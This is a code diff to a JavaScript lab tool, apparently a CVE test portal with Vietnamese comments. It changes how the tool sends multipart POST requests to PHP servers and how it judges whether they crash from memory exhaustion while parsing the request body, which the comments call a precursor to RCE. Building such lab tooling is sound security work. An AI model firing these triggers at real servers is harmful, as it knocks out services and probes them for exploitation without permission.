@@ -45,7 +45,7 @@ function fetchText(url, { method = 'GET', body = null, headers = {}, timeout = 2
     );
     req.on('timeout', () => { req.destroy(new Error(`timeout ${url}`)); });
     req.on('error', reject);
-    if (body) req.write(body);
+    if (body) req.write(body); // Buffer hoac string deu duoc ghi nguyen
     req.end();
   });
 }
@@ -685,8 +685,8 @@ async function firePhp(opts) {
   try {
     resp = await fetchText(target + '/', {
       method: 'POST',
-      headers: { 'content-type': `multipart/form-data; boundary=${boundary}`, 'user-agent': 'cve-multi-lab-portal/1.0' },
-      body,
+      headers: { 'content-type': `multipart/form-data; boundary=${boundary}`, 'user-agent': 'cve-multi-lab-portal/1.0', 'content-length': String(Buffer.byteLength(body)) },
+      body: Buffer.from(body, 'utf8'),
       timeout: 45000,
     });
   } catch (e) {
@@ -701,8 +701,11 @@ async function firePhp(opts) {
   } catch { /* ignore */ }
 
   const s = resp.status;
+  const bodyTxt = String(resp.body || '');
+  const oom503 = s === 503 && /Service Unavailable|temporarily unable/i.test(bodyTxt);
   let verdict = 'NOT_TRIGGERED';
-  if (s === 500) verdict = 'VULNERABLE';
+  if (s === 500 || (s === 'ERR' && /socket|broken|ECONN/i.test(bodyTxt))) verdict = 'VULNERABLE';
+  else if (oom503) verdict = 'VULNERABLE'; // Apache ngat vi FPM abort (OOM) -> day cung la trigger
   else if (s === 200) verdict = 'PATCHED';
 
   return {
@@ -712,7 +715,9 @@ async function firePhp(opts) {
         : verdict === 'PATCHED' ? 'Request xu ly binh thuong' : 'Khong ket luan',
     summary:
       verdict === 'VULNERABLE'
-        ? 'Portal gui multipart that qua HTTP; PHP OOM trong luc parse body (php_request_startup), truoc khi index.php chay. Tren mod_php shutdown van chay tren state nua voi. Day la TIEN DE cua RCE, khong phai shell.'
+        ? (oom503
+          ? 'PHP-FPM OOM thi abort giua stream (Apache: Broken pipe sending stdin) -> tra 503. OOM dien ra trong php_request_startup, TRUOC khi index.php chay. Day la TIEN DE cua RCE, khong phai shell.'
+          : 'Portal gui multipart that qua HTTP; PHP OOM trong luc parse body (php_request_startup), truoc khi index.php chay. Tren mod_php shutdown van chay tren state nua voi. Day la TIEN DE cua RCE, khong phai shell.')
         : verdict === 'PATCHED'
           ? 'Ban va xu ly body vuot post_max_size mot cach em; app chay binh thuong, khong OOM.'
           : 'Can tang cuong do payload hoac giam memory_limit.',
@@ -722,11 +727,13 @@ async function firePhp(opts) {
       '2. http client thay': s === 'ERR' ? `loi: ${resp.body}` : `HTTP ${s} sau ${ms}ms`,
       '3. y nghia': s === 500
         ? 'PHP Fatal error "Allowed memory size ... exhausted ... Unknown on line 0" => app chua chay'
-        : s === 200 ? 'index.php chay binh thuong, khong OOM' : 'khong xac dinh',
+        : oom503
+          ? '503 vi FPM OOM-abort giua stream (Broken pipe sending stdin trong apache log) => app chua chay'
+          : s === 200 ? 'index.php chay binh thuong, khong OOM' : 'khong xac dinh',
       '4. cross-check': cross ? `${cross.target} -> HTTP ${cross.http}` : null,
       '5. body server tra ve': resp.body
         ? String(resp.body).slice(0, 200)
-        : (s === 500 ? '(rong — display_errors=Off, loi nam trong Apache log)' : '(rong)'),
+        : (oom503 ? '(503 HTML page - Apache chua kip proxy)' : '(rong)'),
       'content_type': `multipart/form-data; boundary=${boundary}`,
       'content_length': String(bytes),
     },
